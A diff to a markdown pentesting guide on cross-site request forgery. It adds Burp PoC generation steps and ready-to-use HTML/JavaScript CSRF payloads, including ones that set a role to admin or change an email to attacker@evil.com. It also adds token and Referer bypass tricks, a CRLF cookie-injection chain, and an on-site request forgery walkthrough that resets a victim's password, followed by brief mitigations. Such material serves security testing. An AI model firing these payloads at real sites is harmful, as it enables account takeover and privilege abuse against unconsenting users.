@@ -92,7 +92,12 @@ fetch('/api/heartbeat', {method: 'POST', body: JSON.stringify(data)})
 
 9. **Test third-party dashboards on subdomains** — Grafana, Kibana, Prometheus. Check version, apply known CVEs, test default CSRF posture.
 
-10. **Build PoC HTML page** — Host on a different origin, fire the request, confirm cookies are sent and action executes.
+10. **Generate CSRF PoC with Burp Suite** — Right-click any request in Burp, select Engagement tools → Generate CSRF PoC. Tweak options (method, params, enctype) and copy the HTML. Host it and test in a browser logged into the target.
+    - Burp auto-generates form-based or XHR-based PoCs
+    - Switch method, add/remove params, change enctype in the generator
+    - Always test the generated PoC in a real browser before reporting
+
+11. **Build PoC HTML page** — Host on a different origin, fire the request, confirm cookies are sent and action executes.
 
 11. **Validate CSRF with headed browser** — Use the headed browser to automate PoC validation in a real browser:
 
@@ -201,6 +206,56 @@ curl -s https://monitoring.target.com/api/health | jq '.version'
 # Vulnerable: < 8.3.5, < 8.4.3, < 7.5.15
 ```
 
+### HTML GET PoC
+```html
+<a href="https://target.com/api/setusername?username=attacker">Click Me</a>
+```
+
+### JSON GET PoC
+```html
+<script>
+var xhr = new XMLHttpRequest();
+xhr.open("GET", "https://target.com/api/currentuser");
+xhr.send();
+</script>
+```
+
+### JSON POST PoC (withCredentials)
+```html
+<script>
+var xhr = new XMLHttpRequest();
+xhr.open("POST", "https://target.com/api/setrole");
+xhr.withCredentials = true;
+xhr.setRequestHeader("Content-Type", "application/json;charset=UTF-8");
+xhr.send('{"role":"admin"}');
+</script>
+```
+
+### Multipart Form-Data PoC
+```html
+<script>
+function submitRequest() {
+  var xhr = new XMLHttpRequest();
+  xhr.open("POST", "https://target.com/api/users", true);
+  xhr.setRequestHeader("Accept", "text/html,*/*");
+  xhr.setRequestHeader("Content-Type", "multipart/form-data; boundary=---BOUNDARY");
+  xhr.withCredentials = true;
+  var body = "---BOUNDARY\r\n" +
+    "Content-Disposition: form-data; name=\"action\"\r\n\r\n" +
+    "update\r\n" +
+    "---BOUNDARY\r\n" +
+    "Content-Disposition: form-data; name=\"role\"\r\n\r\n" +
+    "admin\r\n" +
+    "---BOUNDARY--\r\n";
+  var aBody = new Uint8Array(body.length);
+  for (var i = 0; i < aBody.length; i++)
+    aBody[i] = body.charCodeAt(i);
+  xhr.send(new Blob([aBody]));
+}
+</script>
+<form action="#"><input type="button" value="Submit" onclick="submitRequest();" /></form>
+```
+
 ---
 
 ## Common Root Causes
@@ -225,31 +280,163 @@ curl -s https://monitoring.target.com/api/health | jq '.version'
 
 ## Bypass Techniques
 
-### Defense: SameSite=Lax cookies
+### SameSite=Lax cookies
 **Bypass:** Top-level navigation GET requests still work. If the sensitive action can be triggered via GET (or if a redirect chain converts POST→GET), Lax doesn't protect it. Also: subdomains can still set cookies for parent domain.
 
-### Defense: CSRF token present
+### POST to GET method switch
+**Bypass:** Some servers validate CSRF tokens only on POST requests. Switch the method to GET and remove the token parameter. If the endpoint accepts GET for the same action, the entire CSRF protection is bypassed.
+```html
+<form method="GET" action="https://target.com/email/change-email">
+  <input type="hidden" name="email" value="attacker@evil.com">
+</form>
+<script>document.forms[0].submit()</script>
+```
+
+### CSRF token present
 **Bypasses:**
 - Token is static per session — steal via XSS, Referer leakage, or cached page
 - Token not validated server-side — just remove it and try
 - Token validated by length/format only — submit a fake but correctly-formatted value
 - Token tied to session but session is predictable
 
-### Defense: `Content-Type: application/json` enforcement
+### `Content-Type: application/json` enforcement
 **Bypass:** Use `text/plain` enctype with crafted form input names that produce valid JSON. Server receives JSON body, skips CORS preflight.
 
-### Defense: Referer/Origin header check
+### Referer/Origin header check
 **Bypasses:**
 - Null Origin: use sandboxed iframe (`<iframe sandbox="allow-scripts allow-forms">`)
 - Subdomain bypass: if `*.target.com` is trusted and you have XSS on any subdomain
 - Referer stripping: HTTPS→HTTP transitions strip Referer header
 - Weak matching: `target.com.evil.com` passes naive string matching
 
-### Defense: Double-submit cookie pattern
+### Referer suppression via `<meta>` tag
+**Bypass:** If Referer validation depends on the header being present rather than its content, suppress it entirely. Add `<meta name="referrer" content="no-referrer">` inside the form HTML. The browser omits the Referer header, bypassing servers that reject mismatched Referers but accept missing ones.
+```html
+<form method="POST" action="https://target.com/email/change">
+  <input type="hidden" name="email" value="attacker@evil.com">
+  <meta name="referrer" content="no-referrer">
+</form>
+<script>document.forms[0].submit()</script>
+```
+
+### Double-submit cookie pattern
 **Bypass:** If attacker can set cookies (subdomain takeover, cookie injection via HTTP), they can set both the cookie and the form field to matching attacker-controlled values.
 
-### Defense: Custom request header (e.g., `X-Requested-With`)
+### Custom request header (e.g., `X-Requested-With`)
 **Bypass:** Simple requests (form POST, `text/plain`) don't trigger preflight and can't set custom headers — but some servers only check for header *presence*, not value, and some frameworks accept requests without it.
+
+### Token Manipulation Bypasses
+**Change single character** — CSRF token validated against a regex or prefix only:
+```
+token=aaaaaaaaaaaaaaaaaaaaaa  →  token=aaaaaaaaaaaaaaaaaaaaab
+```
+
+**Empty token value** — Some parsers treat a blank parameter as valid:
+```
+token=
+```
+
+**Same-length substitution** — Replace with random chars of equal length:
+```
+token=aaaaaa  →  token=aaabaa
+```
+
+**Decrypt/hash reversal** — Token is encoded rather than random. Try base64 decode:
+```
+token=MTIzNDU2  →  base64 decode → 123456
+```
+
+**Static token prefix** — Token composed of a static + dynamic part. Send only the static part:
+```
+token=vi802jg9f8akd9j123  (vi802jg9f8akd9j = static, 123 = dynamic)
+→ token=vi802jg9f8akd9j
+```
+
+**Null token injection** — Send `token=null` or `token=None`:
+```
+token=null
+token=None
+```
+
+### Clickjacking as CSRF Bypass
+If the page with the vulnerable endpoint is framable (no `X-Frame-Options` / `CSP frame-ancestors`), clickjacking bypasses all CSRF protection because the request originates from the legitimate site. Embed the page in an invisible iframe and trick the victim into clicking the relevant button. This renders token, SameSite, and Origin checks irrelevant since the browser sees a same-origin request.
+
+### Chained CSRF via CRLF Injection
+When CSRF token is tied to a non-session cookie, inject the cookie via CRLF in another endpoint:
+
+**Test Case 1** — Token tied to a separate cookie (two-framework pattern):
+```html
+<form method="POST" action="https://target.com/my-account/change-email">
+  <input type="hidden" name="csrfKey" value="attacker_csrf_key">
+  <input type="hidden" name="email" value="attacker@evil.com">
+  <input type="hidden" name="csrf" value="attacker_csrf_token">
+</form>
+<img src="https://target.com/?search=test%0d%0aSet-Cookie:%20csrfKey=attacker_csrf_key"
+     onerror="document.forms[0].submit()">
+```
+
+**Test Case 2** — Duplicated cookie+param pattern (value just needs to match):
+```html
+<form method="POST" action="https://target.com/my-account/change-email">
+  <input type="hidden" name="csrf" value="fake">
+  <input type="hidden" name="email" value="attacker@evil.com">
+</form>
+<img src="https://target.com/?search=test%0d%0aSet-Cookie:%20csrf=fake"
+     onerror="document.forms[0].submit()">
+```
+
+### Referer Validation Bypass — history.pushState
+When server validates Referer contains the target domain, use `history.pushState` to inject the domain into the URL:
+```html
+<script>
+history.pushState("", "", "/?target.com")
+document.forms[0].submit();
+</script>
+```
+This works when the server checks `Referer.includes('target.com')`.
+
+### Referer Spelling Trick
+Some servers normalize the Referer header name. Try `Referrer` (double r) vs `Referer`:
+```
+Change referrer header to "Referrer" (the correct spelling)
+Some servers only check one variant
+```
+
+---
+
+## On-Site Request Forgery (OSRF)
+
+OSRF is a variant where the forged request originates from the vulnerable application's own domain rather than an external attacker site. The browser sends cookies automatically because the request is same-origin.
+
+### Detection
+Find reflected input in `src` attributes of HTML elements:
+```html
+<img src="OUR_INPUT_HERE">
+<video src="OUR_INPUT_HERE">
+<audio src="OUR_INPUT_HERE">
+<iframe src="OUR_INPUT_HERE">
+```
+
+### Exploitation
+When a GET-based state-changing endpoint exists (e.g., `GET /change_password.php?new_password=test123`), and user-controlled input is reflected in a `src` attribute, an attacker can craft a URL that triggers the action when another user views the profile:
+
+1. Profile page reflects filename in `<img src="uploads/FILENAME">`
+2. Upload with filename set to: `../change_password.php?new_password=pwned123`
+3. When victim visits the attacker's profile, their browser loads: `<img src="../change_password.php?new_password=pwned123">`
+4. The victim's password is changed — same-origin, cookies sent automatically, no CSRF token required
+
+### Mitigation
+- Avoid GET-based state-changing endpoints
+- Validate and restrict `src` attribute values
+- Use CSRF tokens even for same-origin state changes
+
+### Defense-in-Depth Reference
+- **SameSite cookies** — Set `SameSite=Strict` (or `Lax`) on all session cookies. `Strict` blocks all cross-site usage. `Lax` allows top-level GET navigations but blocks POST and script-initiated requests.
+- **CSRF tokens** — Unpredictable, high-entropy, tied to the user's session, validated on every state-changing request.
+- **Custom request headers** — Require a header like `X-Requested-With` or `X-CSRF` that JavaScript cannot set cross-origin without preflight.
+- **Referer/Origin validation** — Reject requests with missing or mismatched Origin/Referer headers, but never rely on Referer alone.
+- **Double-submit cookie pattern** — Send the same random value as a cookie and a request parameter; server checks for match. Weak against cookie injection attacks.
+- For details: [PortSwigger CSRF Guide](https://portswigger.net/web-security/csrf)
 
 ---
 
